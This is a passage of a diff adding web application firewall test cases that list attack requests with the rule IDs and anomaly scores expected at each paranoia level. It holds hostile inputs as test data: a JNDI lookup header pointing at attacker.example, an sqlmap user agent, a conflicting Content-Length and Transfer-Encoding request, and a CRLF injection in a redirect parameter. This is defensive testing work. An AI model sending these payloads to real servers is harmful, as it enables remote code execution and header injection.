+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [5]
+is detection_inbound_anomaly_score [5]
+level 2
+ids 933110 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [5]
+is detection_inbound_anomaly_score [5]
+level 3
+ids 920272 933110 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [5]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [10]
+is detection_inbound_anomaly_score [10]
+level 4
+ids 920272 920273 933110 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [5]
+is inbound_anomaly_score_pl4 [5]
+is blocking_inbound_anomaly_score [15]
+is detection_inbound_anomaly_score [15]
+case java injection in a header
+kind attack
+request GET / 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header X-Api-Version ${jndi:ldap://attacker.example/a}
+level 1
+ids 944150 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [5]
+is detection_inbound_anomaly_score [5]
+level 2
+ids 944150 944151 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [10]
+is detection_inbound_anomaly_score [10]
+level 3
+ids 944150 944151 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [10]
+is detection_inbound_anomaly_score [10]
+level 4
+ids 920274 944150 944151 944152 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [10]
+is blocking_inbound_anomaly_score [20]
+is detection_inbound_anomaly_score [20]
+case scanner agent
+kind attack
+request GET / 1.1
+header Host example.com
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header User-Agent sqlmap/1.8#stable (https://sqlmap.org)
+level 1
+ids 913100 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [5]
+is detection_inbound_anomaly_score [5]
+level 2
+ids 913100 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [5]
+is detection_inbound_anomaly_score [5]
+level 3
+ids 913100 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [5]
+is detection_inbound_anomaly_score [5]
+level 4
+ids 913100 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [5]
+is detection_inbound_anomaly_score [5]
+case bad protocol use: two encodings of length
+kind attack
+request POST /submit 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header Transfer-Encoding chunked
+header Content-Type application/x-www-form-urlencoded
+header Content-Length 3
+body a=1
+level 1
+ids 920181
+is inbound_anomaly_score_pl1 [3]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [3]
+is detection_inbound_anomaly_score [3]
+level 2
+ids 920181
+is inbound_anomaly_score_pl1 [3]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [3]
+is detection_inbound_anomaly_score [3]
+level 3
+ids 920181
+is inbound_anomaly_score_pl1 [3]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [3]
+is detection_inbound_anomaly_score [3]
+level 4
+ids 920181
+is inbound_anomaly_score_pl1 [3]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [3]
+is detection_inbound_anomaly_score [3]
+case bad protocol use: line break in an argument
+kind attack
+request GET /redirect?to=%0d%0aSet-Cookie:+x=1 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+level 1
+ids 921120 921160 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [10]
+is detection_inbound_anomaly_score [10]
+level 2
+ids 921120 921151 921160 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [15]
+is detection_inbound_anomaly_score [15]
+level 3
+ids 920272 921120 921151 921160 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [10]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [25]
+is detection_inbound_anomaly_score [25]
+level 4
+ids 920272 920273 921120 921151 921160 942432 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [10]
+is inbound_anomaly_score_pl4 [8]
+is blocking_inbound_anomaly_score [33]
+is detection_inbound_anomaly_score [33]
